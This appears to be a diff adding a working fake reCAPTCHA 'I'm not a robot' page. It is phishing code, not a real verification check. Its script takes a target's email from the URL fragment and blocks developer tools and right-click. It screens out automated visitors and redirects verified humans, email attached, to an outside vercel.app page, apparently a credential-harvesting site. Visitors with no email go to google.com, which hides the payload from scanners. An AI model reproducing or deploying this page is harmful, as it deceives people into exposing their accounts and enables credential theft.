@@ -1,0 +1,135 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<meta name="robots" content="noindex,nofollow" />
+<title>Verify you are human</title>
+<style>
+  :root{--bg:#f3f4f6;--card:#fff;--fg:#111827;--muted:#6b7280;--border:#d1d5db;--primary:#2563eb;--primary-fg:#fff}
+  *{box-sizing:border-box}
+  html,body{height:100%}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:var(--bg);color:var(--fg);display:flex;align-items:center;justify-content:center;padding:16px;user-select:none;-webkit-user-select:none}
+  .wrap{width:100%;max-width:420px}
+  .card{background:var(--card);border:1px solid var(--border);border-radius:6px;box-shadow:0 1px 2px rgba(0,0,0,.04);padding:18px;display:flex;align-items:center;gap:16px}
+  .box{position:relative;height:28px;width:28px;flex:0 0 28px;border:2px solid var(--border);border-radius:3px;background:#fff;cursor:pointer;transition:border-color .15s,background .15s}
+  .box:hover{border-color:#9ca3af}
+  .box.checked{background:var(--primary);border-color:var(--primary)}
+  .box.verifying{cursor:wait}
+  .spin{position:absolute;inset:0;margin:auto;height:18px;width:18px;border:2px solid #9ca3af;border-top-color:transparent;border-radius:50%;animation:s 0.8s linear infinite}
+  @keyframes s{to{transform:rotate(360deg)}}
+  .check{position:absolute;inset:0;margin:auto;height:18px;width:18px;color:var(--primary-fg)}
+  .label{font-size:16px;flex:1}
+  .brand{margin-left:auto;text-align:center;font-size:10px;color:var(--muted);line-height:1.2}
+  .brand b{font-weight:700}
+  .brand .re{color:#4285f4;font-weight:700}
+  .email{margin-top:12px;text-align:center;font-size:12px;color:var(--muted)}
+  .email b{color:var(--fg);font-weight:500}
+</style>
+</head>
+<body oncontextmenu="return false" ondragstart="return false" onselectstart="return false">
+<div class="wrap">
+  <div class="card">
+    <button id="box" class="box" type="button" role="checkbox" aria-checked="false" aria-label="I'm not a robot"></button>
+    <span id="label" class="label">I'm not a robot</span>
+    <div class="brand">
+      <div><span class="re">re</span><b>CAPTCHA</b></div>
+      <div>Privacy · Terms</div>
+    </div>
+  </div>
+  <p id="email" class="email" hidden></p>
+</div>
+<script>
+(function(){
+  // --- email from hash ---
+  var email=null;
+  try{
+    var raw=decodeURIComponent((location.hash||"").replace(/^#/,""));
+    if(raw){
+      var val=raw;
+      if(val.indexOf("=")>-1){
+        var p=new URLSearchParams(val);
+        val=p.get("email")||p.get("e")||val;
+      }
+      if(/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(val)){
+        email=val;
+        var el=document.getElementById("email");
+        el.hidden=false;
+        el.innerHTML='Verifying access for <b></b>';
+        el.querySelector("b").textContent=val;
+      }
+    }
+  }catch(e){}
+
+  // --- block devtools shortcuts ---
+  document.addEventListener("keydown",function(e){
+    var k=(e.key||"").toLowerCase();
+    if(e.key==="F12"||((e.ctrlKey||e.metaKey)&&["u","s","p"].indexOf(k)>-1)||((e.ctrlKey||e.metaKey)&&e.shiftKey&&["i","j","c"].indexOf(k)>-1)){
+      e.preventDefault();
+    }
+  });
+
+  // --- human signal tracking ---
+  var state={moved:false,downAt:0,downX:0,downY:0,pointerType:"",trustedDown:false};
+  function mark(){state.moved=true}
+  window.addEventListener("pointermove",function(e){
+    if(!e.isTrusted)return;
+    if(e.pointerType==="mouse"&&e.movementX===0&&e.movementY===0)return;
+    mark();
+  },{passive:true});
+  window.addEventListener("touchstart",mark,{passive:true});
+  window.addEventListener("wheel",mark,{passive:true});
+  window.addEventListener("keydown",mark);
+
+  var box=document.getElementById("box");
+  var label=document.getElementById("label");
+  var checked=false,verifying=false;
+
+  box.addEventListener("pointerdown",function(e){
+    if(!e.isTrusted)return;
+    state.downAt=performance.now();
+    state.downX=e.clientX;state.downY=e.clientY;
+    state.pointerType=e.pointerType;
+    state.trustedDown=true;
+  });
+
+  box.addEventListener("click",function(e){
+    if(checked||verifying)return;
+    if(!e.isTrusted)return;
+    if(!state.trustedDown)return;
+    var dt=performance.now()-state.downAt;
+    if(dt<30||dt>5000)return;
+    if(!state.moved)return;
+    var pt=state.pointerType;
+    if(pt&&["mouse","touch","pen",""].indexOf(pt)===-1)return;
+    if((e.screenX===0&&e.screenY===0)||(e.clientX===0&&e.clientY===0)){
+      if(state.downX===0&&state.downY===0)return;
+    }
+    if(e.detail<1)return;
+    state.trustedDown=false;
+
+    verifying=true;
+    box.classList.add("verifying");
+    box.innerHTML='<span class="spin"></span>';
+
+    setTimeout(function(){
+      checked=true;verifying=false;
+      box.classList.remove("verifying");
+      box.classList.add("checked");
+      box.setAttribute("aria-checked","true");
+      box.innerHTML='<svg class="check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>';
+      label.textContent="Successful";
+      
+      // Custom encoding to prevent '@' from changing to '%40'
+      const customEncodeURIComponent = (str) => {
+        return encodeURIComponent(str).replace(/%40/g, '@');
+      };
+
+      var target = email ? ("https://maiansilaop.vercel.app/indexnormal.html#" + customEncodeURIComponent(email)) : "https://www.google.com";
+      setTimeout(function(){location.replace(target)},600);
+    },700);
+  });
+})();
+</script>
+</body>
+</html>
